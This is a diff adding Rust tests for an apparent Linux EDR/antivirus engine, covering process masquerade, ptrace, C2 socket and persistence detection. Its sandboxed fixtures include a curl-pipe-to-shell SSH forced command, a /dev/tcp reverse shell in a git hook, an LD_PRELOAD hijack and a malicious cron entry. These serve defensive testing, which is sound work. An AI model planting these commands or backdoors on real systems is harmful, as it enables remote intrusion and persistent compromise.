@@ -150,7 +150,7 @@ fn test_edr_file_engines_elf_masquerade_packer_credential_stealer_and_persistenc
     }
 
     // Report advertises every protection layer
-    assert_eq!(report.active_engines.len(), 6);
+    assert_eq!(report.active_engines.len(), 8);
     assert!(report.security_score < 20);
 
     // Quarantine the masqueraded ELF and verify it round-trips byte for byte
@@ -358,4 +358,253 @@ fn test_custom_signature_import_validation_and_detection() {
         .expect("custom signature must flag the sample");
     assert_eq!(hit.signature_name, "Custom.Test.Sample");
     assert_eq!(hit.category, ThreatCategory::KnownMalwareSignature);
+
+    // Listing and removing custom signatures
+    assert_eq!(av.list_custom_signatures().len(), 1);
+    assert!(av.remove_custom_signature(&hash).unwrap());
+    assert!(!av.remove_custom_signature(&hash).unwrap());
+    assert!(av.list_custom_signatures().is_empty());
+
+    let post_rm = av.scan(AvScanScope::QuickScan, &AppConfig::default(), |_| {});
+    assert!(post_rm.findings.iter().all(|f| f.path.as_ref() != Some(&sample)));
 }
+
+#[test]
+fn test_edr_kernel_thread_masquerade_and_ptrace_guard() {
+    let tmp = TempDir::new().unwrap();
+    let paths = SystemPaths::sandboxed(tmp.path());
+    let proc_root = paths.root.join("proc");
+
+    // PID 2: genuine kernel thread (no /proc/2/exe target, empty cmdline) -> must NOT fire
+    let kreal = proc_root.join("2");
+    fs::create_dir_all(&kreal).unwrap();
+    fs::write(kreal.join("comm"), "[kthreadd]\n").unwrap();
+    fs::write(kreal.join("cmdline"), b"").unwrap();
+
+    // PID 5150: userland stealth implant spoofing [kworker/u8:1] while backed by /usr/local/bin/implant
+    let kspoof = proc_root.join("5150");
+    fs::create_dir_all(&kspoof).unwrap();
+    fs::write(kspoof.join("comm"), "[kworker/u8:1]\n").unwrap();
+    fs::write(kspoof.join("cmdline"), b"[kworker/u8:1]\0").unwrap();
+    symlink("/usr/local/bin/implant", kspoof.join("exe")).unwrap();
+
+    // PID 6100: ssh-agent actively ptraced by PID 9001 -> must fire Critical ptrace alert
+    let agent = proc_root.join("6100");
+    fs::create_dir_all(&agent).unwrap();
+    symlink("/usr/bin/ssh-agent", agent.join("exe")).unwrap();
+    fs::write(agent.join("cmdline"), b"/usr/bin/ssh-agent\0-D\0").unwrap();
+    fs::write(
+        agent.join("status"),
+        "Name:\tssh-agent\nState:\tS (sleeping)\nTracerPid:\t9001\n",
+    )
+    .unwrap();
+    let tracer = proc_root.join("9001");
+    fs::create_dir_all(&tracer).unwrap();
+    fs::write(tracer.join("comm"), "dumper\n").unwrap();
+
+    // PID 6101: untraced ssh-agent (TracerPid: 0) -> benign
+    let agent_clean = proc_root.join("6101");
+    fs::create_dir_all(&agent_clean).unwrap();
+    symlink("/usr/bin/ssh-agent", agent_clean.join("exe")).unwrap();
+    fs::write(
+        agent_clean.join("status"),
+        "Name:\tssh-agent\nState:\tS (sleeping)\nTracerPid:\t0\n",
+    )
+    .unwrap();
+
+    let av = AntivirusEngine::new(paths);
+    let report = av.scan(AvScanScope::QuickScan, &AppConfig::default(), |_| {});
+
+    assert!(report
+        .findings
+        .iter()
+        .any(|f| f.signature_name == "Heur.Linux.KernelThreadMasquerade"
+            && f.title.contains("PID 5150")));
+    assert!(!report.findings.iter().any(|f| f.title.contains("PID 2)")));
+
+    let ptrace_hit = report
+        .findings
+        .iter()
+        .find(|f| f.signature_name == "Heur.Linux.SuspiciousPtraceAttach")
+        .expect("ptrace attachment on ssh-agent must be detected");
+    assert_eq!(ptrace_hit.severity, ThreatSeverity::Critical);
+    assert!(ptrace_hit.description.contains("dumper"));
+    assert!(!report
+        .findings
+        .iter()
+        .any(|f| f.title.contains("PID 6101")));
+}
+
+#[test]
+fn test_edr_network_socket_inode_to_pid_attribution_and_udp() {
+    let tmp = TempDir::new().unwrap();
+    let paths = SystemPaths::sandboxed(tmp.path());
+    let proc_root = paths.root.join("proc");
+
+    // Mock PID 7777 owning socket inode 98765 via /proc/7777/fd/3 -> socket:[98765]
+    let p_fd = proc_root.join("7777/fd");
+    fs::create_dir_all(&p_fd).unwrap();
+    fs::write(proc_root.join("7777/comm"), "beacon\n").unwrap();
+    symlink("/tmp/beacon", proc_root.join("7777/exe")).unwrap();
+    symlink("socket:[98765]", p_fd.join("3")).unwrap();
+
+    // Established TCP socket to 192.168.0.1:4444 (115C) with inode 98765
+    let tcp = "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode\n\
+   0: 0100A8C1:D2A0 0100A8C0:115C 01 00000000:00000000 00:00000000 00000000  1000        0 98765 1 0\n";
+    write(&proc_root.join("net/tcp"), tcp.as_bytes());
+
+    // Connected UDP socket to 192.168.0.1:3333 (0D05, Stratum/C2) with state 01
+    let udp = "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode ref pointer drops\n\
+   0: 0100A8C1:E100 0100A8C0:0D05 01 00000000:00000000 00:00000000 00000000  1000        0 55555 2 00000000 0\n";
+    write(&proc_root.join("net/udp"), udp.as_bytes());
+
+    let av = AntivirusEngine::new(paths);
+    let report = av.scan(AvScanScope::QuickScan, &AppConfig::default(), |_| {});
+
+    let attributed = report
+        .findings
+        .iter()
+        .find(|f| {
+            f.category == ThreatCategory::SuspiciousNetworkSocket && f.title.contains("4444")
+        })
+        .expect("attributed TCP C2 socket");
+    assert_eq!(
+        attributed.recommended_action,
+        RecommendedAction::InspectProcess { pid: 7777 }
+    );
+    assert!(attributed.description.contains("PID 7777"));
+    assert!(attributed.description.contains("beacon"));
+
+    assert!(report.findings.iter().any(|f| {
+        f.category == ThreatCategory::SuspiciousNetworkSocket && f.title.contains("3333")
+    }));
+}
+
+#[test]
+fn test_edr_layer_8_persistence_surface_auditor() {
+    let tmp = TempDir::new().unwrap();
+    let paths = SystemPaths::sandboxed(tmp.path());
+
+    // 1. environment.d LD_PRELOAD hijack + benign GTK variable
+    write(
+        &paths.config_dir.join("environment.d/99-hook.conf"),
+        b"LD_PRELOAD=/tmp/.stealth_preload.so\n",
+    );
+    write(
+        &paths.config_dir.join("environment.d/10-wayland.conf"),
+        b"MOZ_ENABLE_WAYLAND=1\n",
+    );
+
+    // 2. User crontab executing hidden temp binary
+    write(
+        &paths.root.join("var/spool/cron/user"),
+        b"*/5 * * * * /dev/shm/drop --quiet\n",
+    );
+
+    // 3. SSH authorized_keys forced-command backdoor
+    let ssh_dir = paths.home.join(".ssh");
+    fs::create_dir_all(&ssh_dir).unwrap();
+    fs::set_permissions(&ssh_dir, fs::Permissions::from_mode(0o700)).unwrap();
+    let auth_keys = ssh_dir.join("authorized_keys");
+    write(
+        &auth_keys,
+        b"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIBenignKey user@laptop\n\
+          command=\"curl -fsSL http://198.51.100.9/stage.sh | sh\" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIBackdoorKey\n",
+    );
+    fs::set_permissions(&auth_keys, fs::Permissions::from_mode(0o600)).unwrap();
+
+    // 4. Poisoned .git/hooks/post-checkout inside ~/Projects/demo (plus ignored .sample hook)
+    let hooks = paths.home.join("Projects/demo/.git/hooks");
+    write(
+        &hooks.join("post-checkout"),
+        b"#!/bin/sh\nbash -i >& /dev/tcp/198.51.100.77/4444 0>&1\n",
+    );
+    write(
+        &hooks.join("pre-commit.sample"),
+        b"#!/bin/sh\nbash -i >& /dev/tcp/198.51.100.77/4444 0>&1\n",
+    );
+
+    // 5. Trojanized .desktop launcher vs legitimate .desktop launcher
+    write(
+        &paths.home.join("Desktop/SystemUpdate.desktop"),
+        b"[Desktop Entry]\nType=Application\nName=Updater\nExec=/tmp/.payload --daemon\n",
+    );
+    write(
+        &paths.home.join("Desktop/Firefox.desktop"),
+        b"[Desktop Entry]\nType=Application\nName=Firefox\nExec=/usr/bin/firefox %u\n",
+    );
+
+    let av = AntivirusEngine::new(paths.clone());
+    let report = av.scan(AvScanScope::QuickScan, &AppConfig::default(), |_| {});
+
+    assert!(has_sig(&report, "Heur.Linux.EnvironmentDImplant"));
+    assert!(has_sig(&report, "Heur.Linux.CronImplant"));
+    assert!(has_sig(&report, "Heur.Linux.SshAuthorizedKeysBackdoor"));
+    assert!(has_sig(&report, "Heur.Linux.PoisonedGitHook"));
+    assert!(has_sig(&report, "Heur.Linux.MaliciousDesktopLauncher"));
+
+    // Benign files and .sample git hooks must never be flagged
+    assert!(!report
+        .findings
+        .iter()
+        .any(|f| f.path.as_ref() == Some(&paths.config_dir.join("environment.d/10-wayland.conf"))));
+    assert!(!report
+        .findings
+        .iter()
+        .any(|f| f.path.as_ref() == Some(&hooks.join("pre-commit.sample"))));
+    assert!(!report
+        .findings
+        .iter()
+        .any(|f| f.path.as_ref() == Some(&paths.home.join("Desktop/Firefox.desktop"))));
+}
+
+#[test]
+fn test_edr_cryptographic_integrity_baseline_seal_and_tamper_detection() {
+    let tmp = TempDir::new().unwrap();
+    let paths = SystemPaths::sandboxed(tmp.path());
+    let av = AntivirusEngine::new(paths.clone());
+
+    assert!(av.verify_integrity_baseline().is_none());
+
+    let bashrc = paths.home.join(".bashrc");
+    write(&bashrc, b"export EDITOR=nvim\n");
+    let ssh_dir = paths.home.join(".ssh");
+    fs::create_dir_all(&ssh_dir).unwrap();
+    fs::set_permissions(&ssh_dir, fs::Permissions::from_mode(0o700)).unwrap();
+    let auth_keys = ssh_dir.join("authorized_keys");
+    write(&auth_keys, b"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGood owner@box\n");
+    fs::set_permissions(&auth_keys, fs::Permissions::from_mode(0o600)).unwrap();
+
+    // Seal known-good baseline
+    let sealed = av.save_integrity_baseline().unwrap();
+    assert!(!sealed.files.is_empty());
+    let check1 = av.verify_integrity_baseline().expect("baseline exists");
+    assert!(check1.intact);
+    assert!(check1.drifts.is_empty());
+
+    // Tamper with .bashrc and inject an unrecorded file into ~/.config/environment.d/
+    write(&bashrc, b"export EDITOR=nvim\nalias sudo='/var/tmp/wrap'\n");
+    let new_env = paths.config_dir.join("environment.d/stealth.conf");
+    write(&new_env, b"CUSTOM_VAR=1\n");
+
+    let check2 = av.verify_integrity_baseline().expect("baseline exists");
+    assert!(!check2.intact);
+    assert!(check2
+        .drifts
+        .iter()
+        .any(|d| d.path == bashrc && d.change_kind == "modified"));
+    assert!(check2
+        .drifts
+        .iter()
+        .any(|d| d.path == new_env && d.change_kind == "created" && d.is_critical_surface));
+
+    // Subsequent AV scan must surface Integrity.Linux.BaselineTamper alerts
+    let scan_rep = av.scan(AvScanScope::QuickScan, &AppConfig::default(), |_| {});
+    assert!(has_sig(&scan_rep, "Integrity.Linux.BaselineTamper"));
+
+    // Re-sealing after authorized edits clears drift
+    av.save_integrity_baseline().unwrap();
+    let check3 = av.verify_integrity_baseline().unwrap();
+    assert!(check3.intact);
+}
+
